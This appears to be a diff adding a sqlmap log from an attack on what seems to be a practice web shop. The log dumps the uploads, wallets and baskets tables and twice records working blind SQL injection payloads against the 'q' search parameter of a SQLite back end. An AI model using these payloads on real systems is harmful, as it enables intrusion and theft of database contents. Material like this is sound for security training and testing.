+| 5  | 13     | Sorted the pieces, starting assembly process...      | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/sorted-the-pieces,-starting-assembly-process-1721152307290.jpg         | 2026-11-08 21:54:26.331 +00:00 |
+| 6  | 13     | Building something literally bottom up...            | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/building-something-literally-bottom-up-1721152342603.jpg               | 2026-11-08 21:54:26.331 +00:00 |
+| 7  | 13     | Putting in the hardware...                           | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/putting-in-the-hardware-1721152366854.jpg                              | 2026-11-08 21:54:26.331 +00:00 |
+| 8  | 13     | Everything up and running!                           | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/everything-up-and-running!-1721152385146.jpg                           | 2026-11-08 21:54:26.331 +00:00 |
+| 9  | 18     | I love going hiking here...                          | 2026-11-08 21:54:26.342 +00:00 | assets/public/images/uploads/favorite-hiking-place.png                                              | 2026-11-08 21:54:26.342 +00:00 |
+| 10 | 19     | My old workplace...                                  | 2026-11-08 21:54:26.345 +00:00 | assets/public/images/uploads/IMG_4253.jpg                                                           | 2026-11-08 21:54:26.345 +00:00 |
++----+--------+------------------------------------------------------+--------------------------------+-----------------------------------------------------------------------------------------------------+--------------------------------+
+
+Database: <current>
+Table: Wallets
+[22 entries]
++----+--------+---------+--------------------------------+--------------------------------+
+| id | UserId | balance | createdAt                      | updatedAt                      |
++----+--------+---------+--------------------------------+--------------------------------+
+| 1  | 1      | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 2  | 2      | 100     | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 3  | 3      | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 4  | 4      | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 5  | 5      | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 6  | 6      | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 7  | 7      | 100     | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 8  | 8      | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 9  | 9      | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 10 | 10     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 11 | 11     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 12 | 12     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 13 | 13     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 14 | 14     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 15 | 15     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 16 | 16     | 100     | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 17 | 17     | 200     | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 18 | 18     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 19 | 19     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 20 | 20     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 21 | 21     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 22 | 22     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
++----+--------+---------+--------------------------------+--------------------------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 8310=8310 AND 'QbTW%'='QbTW
+
+    Type: time-based blind
+    Title: SQLite > 2.0 AND time-based blind (heavy query)
+    Payload: q=test%' AND 4821=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'OlNa%'='OlNa
+---
+back-end DBMS: SQLite
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 8310=8310 AND 'QbTW%'='QbTW
+
+    Type: time-based blind
+    Title: SQLite > 2.0 AND time-based blind (heavy query)
+    Payload: q=test%' AND 4821=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'OlNa%'='OlNa
+---
+back-end DBMS: SQLite
+Database: <current>
+Table: Baskets
+[5 entries]
++----+--------+--------+--------------------------------+--------------------------------+
+| id | UserId | coupon | createdAt                      | updatedAt                      |
++----+--------+--------+--------------------------------+--------------------------------+
+| 1  | 1      | NULL   | 2026-11-08 21:54:26.033 +00:00 | 2026-11-08 21:54:26.033 +00:00 |
+| 2  | 2      | NULL   | 2026-11-08 21:54:26.033 +00:00 | 2026-11-08 21:54:26.033 +00:00 |
+| 3  | 3      | NULL   | 2026-11-08 21:54:26.033 +00:00 | 2026-11-08 21:54:26.033 +00:00 |
+| 4  | 11     | NULL   | 2026-11-08 21:54:26.033 +00:00 | 2026-11-08 21:54:26.033 +00:00 |
+| 5  | 16     | NULL   | 2026-11-08 21:54:26.033 +00:00 | 2026-11-08 21:54:26.033 +00:00 |
++----+--------+--------+--------------------------------+--------------------------------+
+
